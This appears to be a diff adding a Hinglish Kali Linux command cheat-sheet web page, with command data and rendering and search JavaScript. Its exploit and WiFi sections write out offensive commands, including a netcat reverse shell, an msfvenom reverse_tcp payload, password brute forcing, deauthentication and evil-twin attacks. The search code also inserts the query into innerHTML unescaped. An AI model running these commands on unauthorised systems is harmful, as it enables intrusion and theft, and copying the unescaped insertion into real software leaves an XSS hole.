+    { cmd:'snmpwalk -c public -v1 target', desc:'SNMP se device info gather karo', example:'snmpwalk -c public -v1 192.168.1.1', tag:'snmp', type:'danger' },
+    { cmd:'dmitry -winsepo out.txt target', desc:'All-in-one info gathering tool', example:'dmitry -winsepo result.txt example.com', tag:'osint', type:'danger' },
+    { cmd:'maltego', desc:'Graphical OSINT mapping tool (GUI)', example:'maltego &  # GUI launch hogi', tag:'osint', type:'info' },
+    { cmd:'shodan search apache', desc:'Shodan CLI se internet exposed devices dhundho', example:'shodan search "port:22 country:IN"\nshodan host 8.8.8.8', tag:'osint', type:'danger' },
+  ],
+  exploit: [
+    { cmd:'msfconsole', desc:'Metasploit Framework start karo — world ka #1 pentest tool', example:'msfconsole\nmsf6 > help', tag:'metasploit', type:'danger', warn:'Sirf CTF aur authorized pentesting mein.' },
+    { cmd:'msfvenom -p ... -f exe', desc:'Custom payload/exploit banao (reverse shell, etc.)', example:'msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=192.168.1.5 LPORT=4444 -f exe > shell.exe', tag:'payload', type:'danger', warn:'Illegal use pe FIR ho sakti hai.' },
+    { cmd:'searchsploit apache 2.4', desc:'Exploit Database mein exploits dhundho offline', example:'searchsploit openssh 7.2\nsearchsploit -m 12345', tag:'exploitdb', type:'danger' },
+    { cmd:'sqlmap -u "http://site/?id=1"', desc:'SQL Injection automatically test aur exploit karo', example:'sqlmap -u "http://target.com/page.php?id=1" --dbs --batch', tag:'sqli', type:'danger', warn:'Sirf authorized web apps pe.' },
+    { cmd:'hydra -l user -P wordlist host', desc:'Login brute force — SSH, FTP, HTTP, etc.', example:'hydra -l admin -P /usr/share/wordlists/rockyou.txt ssh://192.168.1.10', tag:'brute', type:'danger' },
+    { cmd:'john --wordlist=rockyou.txt hash.txt', desc:'Password hashes crack karo (John the Ripper)', example:'john --wordlist=/usr/share/wordlists/rockyou.txt hashes.txt', tag:'crack', type:'danger' },
+    { cmd:'hashcat -m 0 hash.txt wordlist', desc:'GPU se password hashes crack karo (faster)', example:'hashcat -m 0 -a 0 hash.txt rockyou.txt', tag:'crack', type:'danger' },
+    { cmd:'nc -lvnp 4444', desc:'Netcat listener chalao (reverse shell receive karo)', example:'nc -lvnp 4444\n# Dusri taraf: nc 192.168.1.5 4444 -e /bin/bash', tag:'shell', type:'danger' },
+    { cmd:'burpsuite', desc:'Web application proxy/interceptor (GUI)', example:'burpsuite &  # Proxy: 127.0.0.1:8080', tag:'web', type:'danger' },
+    { cmd:'wpscan --url http://site', desc:'WordPress vulnerabilities scan karo', example:'wpscan --url http://target.com --enumerate u,p', tag:'cms', type:'danger' },
+    { cmd:'beef-xss', desc:'Browser Exploitation Framework (XSS attacks)', example:'beef-xss\n# Dashboard: http://127.0.0.1:3000/ui/panel', tag:'xss', type:'danger', warn:'Sirf authorized aur CTF environments mein.' },
+    { cmd:'setoolkit', desc:'Social Engineering Toolkit — phishing, credential harvest', example:'sudo setoolkit', tag:'se', type:'danger', warn:'Illegal phishing pe criminal charges lagte hain.' },
+    { cmd:'impacket-psexec user:pass@target', desc:'Windows remote code execution (impacket suite)', example:'impacket-psexec administrator:Password1@192.168.1.10', tag:'windows', type:'danger' },
+    { cmd:'evil-winrm -i target -u user -p pass', desc:'Windows Remote Management se shell lo', example:'evil-winrm -i 192.168.1.10 -u Administrator -p Password1', tag:'windows', type:'danger' },
+  ],
+  wifi: [
+    { cmd:'iwconfig', desc:'Wireless interfaces aur unki status dekho', example:'iwconfig\niwconfig wlan0', tag:'wireless', type:'info' },
+    { cmd:'airmon-ng start wlan0', desc:'WiFi adapter ko monitor mode mein daalo', example:'sudo airmon-ng start wlan0\n# Creates wlan0mon', tag:'aircrack', type:'danger', warn:'Monitor mode sirf authorized testing mein use karo.' },
+    { cmd:'airodump-ng wlan0mon', desc:'Nearby WiFi networks scan karo (BSSID, channel, encryption)', example:'sudo airodump-ng wlan0mon\nsudo airodump-ng -c 6 --bssid AA:BB:CC:DD:EE:FF -w capture wlan0mon', tag:'aircrack', type:'danger' },
+    { cmd:'aireplay-ng -0 10 -a BSSID wlan0mon', desc:'Deauthentication attack — clients disconnect karo (handshake capture ke liye)', example:'sudo aireplay-ng -0 10 -a AA:BB:CC:DD:EE:FF wlan0mon', tag:'aircrack', type:'danger', warn:'Doosre ka WiFi disconnect karna illegal hai!' },
+    { cmd:'aircrack-ng -w wordlist capture.cap', desc:'Captured handshake se WPA/WPA2 password crack karo', example:'aircrack-ng -w /usr/share/wordlists/rockyou.txt capture-01.cap', tag:'aircrack', type:'danger' },
+    { cmd:'airmon-ng stop wlan0mon', desc:'Monitor mode band karo (normal mode mein wapas)', example:'sudo airmon-ng stop wlan0mon', tag:'aircrack', type:'info' },
+    { cmd:'wash -i wlan0mon', desc:'WPS enabled networks dhundho', example:'sudo wash -i wlan0mon', tag:'wps', type:'danger' },
+    { cmd:'reaver -i wlan0mon -b BSSID -vv', desc:'WPS PIN brute force (WPA crack)', example:'sudo reaver -i wlan0mon -b AA:BB:CC:DD:EE:FF -vv', tag:'wps', type:'danger', warn:'Sirf apne test router pe.' },
+    { cmd:'hcxdumptool -i wlan0 -o out.pcapng', desc:'PMKID capture karo (without client needed)', example:'sudo hcxdumptool -i wlan0 -o out.pcapng --enable_status=1', tag:'pmkid', type:'danger' },
+    { cmd:'hcxtools/hcxpcapngtool -z hash.txt in.pcapng', desc:'PCAPNG se hashcat format mein convert karo', example:'hcxpcapngtool -z pmkid.txt capture.pcapng', tag:'pmkid', type:'danger' },
+    { cmd:'iw dev wlan0 set type monitor', desc:'iw se monitor mode set karo', example:'sudo ip link set wlan0 down\nsudo iw dev wlan0 set type monitor\nsudo ip link set wlan0 up', tag:'wireless', type:'danger' },
+    { cmd:'hostapd-wpe', desc:'Evil twin / rogue access point banao (credentials capture)', example:'sudo hostapd-wpe hostapd-wpe.conf', tag:'evil-twin', type:'danger', warn:'Yeh attack sirf authorized testing environments mein legal hai.' },
+  ],
+  forensics: [
+    { cmd:'autopsy', desc:'Graphical digital forensics suite — disk analysis', example:'autopsy &  # Browser mein http://localhost:9999 open hogi', tag:'tool', type:'info' },
+    { cmd:'dd if=/dev/sda of=disk.img bs=4M', desc:'Bit-for-bit disk image banao (evidence copy)', example:'sudo dd if=/dev/sdb of=/tmp/evidence.img bs=4M status=progress', tag:'imaging', type:'danger', warn:'Wrong if/of se data delete ho sakta hai!' },
+    { cmd:'strings file | grep -i pass', desc:'Binary file se readable strings nikalo', example:'strings malware.exe | grep -i password', tag:'analysis', type:'info' },
+    { cmd:'file mystery.bin', desc:'File ka actual type pata karo (magic bytes se)', example:'file unknown.bin\nfile -i document.pdf', tag:'analysis', type:'info' },
+    { cmd:'binwalk -e firmware.bin', desc:'Binary files mein embedded files dhundho aur extract karo', example:'binwalk -e router_firmware.bin', tag:'reverse', type:'info' },
+    { cmd:'volatility -f mem.raw imageinfo', desc:'RAM dump ka analysis karo (processes, passwords, etc.)', example:'volatility -f memory.raw --profile=Win7SP1x64 pslist', tag:'memory', type:'info' },
+    { cmd:'foremost -i disk.img -o output/', desc:'Deleted files recover karo disk image se', example:'sudo foremost -i evidence.img -o /tmp/recovered/', tag:'recovery', type:'info' },
+    { cmd:'sha256sum file', desc:'File ka hash nikalo (integrity check)', example:'sha256sum evidence.img\nmd5sum suspect_file.exe', tag:'hash', type:'info' },
+    { cmd:'exiftool image.jpg', desc:'Image/file mein embedded metadata dekho', example:'exiftool photo.jpg | grep GPS\nexiftool -all= clean.jpg', tag:'metadata', type:'info' },
+    { cmd:'wireshark capture.pcap', desc:'Network capture file GUI mein analyse karo', example:'wireshark capture.pcap &\ntshark -r capture.pcap -Y "http"', tag:'network', type:'info' },
+  ]
+};
+
+// Render all sections
+let totalCommands = 0;
+Object.entries(data).forEach(([key, cmds]) => {
+  const grid = document.getElementById('grid-' + key);
+  if (!grid) return;
+  totalCommands += cmds.length;
+  cmds.forEach((c, i) => {
+    const card = document.createElement('div');
+    card.className = 'cmd-card ' + (c.type || 'info');
+    card.dataset.cmd = (c.cmd + ' ' + c.desc + ' ' + c.tag).toLowerCase();
+    card.dataset.section = key;
+    
+    const tagClass = c.type === 'danger' ? 'red' : c.type === 'success' ? 'green' : '';
+    const warnHtml = c.warn ? `<div class="warning-box">${c.warn}</div>` : '';
+    
+    card.innerHTML = `
+      <div class="cmd-header" onclick="toggleCard(this)">
+        <span class="cmd-code">${escHtml(c.cmd)}</span>
+        <span class="cmd-tag ${tagClass}">${escHtml(c.tag)}</span>
+        <button class="copy-btn" onclick="copyCmd(event, this, \`${escJs(c.cmd)}\`)">COPY</button>
+        <span class="chevron">▶</span>
+      </div>
+      <div class="cmd-body">
+        <div class="cmd-desc">${escHtml(c.desc)}</div>
+        <div class="example-label">EXAMPLE</div>
+        <div class="cmd-example">${escHtml(c.example)}</div>
+        ${warnHtml}
+      </div>
+    `;
+    grid.appendChild(card);
+  });
+});
+
+document.getElementById('totalCount').textContent = totalCommands;
+
+function escHtml(s) {
+  return String(s).replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;');
+}
+function escJs(s) {
+  return String(s).replace(/\\/g,'\\\\').replace(/`/g,'\\`').replace(/\$/g,'\\$');
+}
+
+function toggleCard(header) {
+  const body = header.nextElementSibling;
+  const chev = header.querySelector('.chevron');
+  const isOpen = body.classList.contains('open');
+  body.classList.toggle('open', !isOpen);
+  chev.classList.toggle('open', !isOpen);
+}
+
+function copyCmd(e, btn, cmd) {
+  e.stopPropagation();
+  navigator.clipboard.writeText(cmd).then(() => {
+    btn.textContent = 'COPIED!';
+    btn.classList.add('copied');
+    setTimeout(() => { btn.textContent = 'COPY'; btn.classList.remove('copied'); }, 1500);
+  });
+}
+
+let currentSection = 'home';
+
+function showSection(id) {
+  document.querySelectorAll('.section').forEach(s => s.classList.remove('active'));
+  document.querySelectorAll('.nav-item').forEach(n => n.classList.remove('active'));
+  
+  const sec = document.getElementById('sec-' + id);
+  if (sec) { sec.classList.add('active'); currentSection = id; }
+  
+  const navItems = document.querySelectorAll('.nav-item');
+  navItems.forEach(n => {
+    if (n.getAttribute('onclick') === `showSection('${id}')`) n.classList.add('active');
+  });
+  
+  document.getElementById('search-results').classList.remove('active');
+  document.getElementById('searchInput').value = '';
+}
+
+// Search
+document.getElementById('searchInput').addEventListener('input', function() {
+  const q = this.value.trim().toLowerCase();
+  if (!q) {
+    document.getElementById('search-results').classList.remove('active');
+    document.getElementById('sec-' + currentSection).classList.add('active');
+    return;
+  }
+  
+  document.querySelectorAll('.section').forEach(s => s.classList.remove('active'));
+  
+  const sr = document.getElementById('search-results');
+  sr.classList.add('active');
+  
+  const allCards = document.querySelectorAll('[data-cmd]');
+  let results = [];
+  allCards.forEach(card => {
+    if (card.dataset.cmd.includes(q)) results.push(card.cloneNode(true));
+  });
+  
+  if (results.length === 0) {
+    sr.innerHTML = `<div class="no-results">❌ "${q}" ke liye koi command nahi mili</div>`;
+  } else {
+    sr.innerHTML = `<div class="section-header" style="margin-bottom:16px"><span class="section-icon">🔍</span><div><div class="section-title">SEARCH RESULTS</div><div class="section-desc">${results.length} commands mile "${q}" ke liye</div></div></div><div class="cmd-grid"></div>`;
+    const grid = sr.querySelector('.cmd-grid');
+    results.forEach(card => {
+      // Re-attach event listeners
+      const header = card.querySelector('.cmd-header');
+      if (header) header.setAttribute('onclick', 'toggleCard(this)');
+      grid.appendChild(card);
+    });
+  }
+});
+</script>
+</body>
+</html>
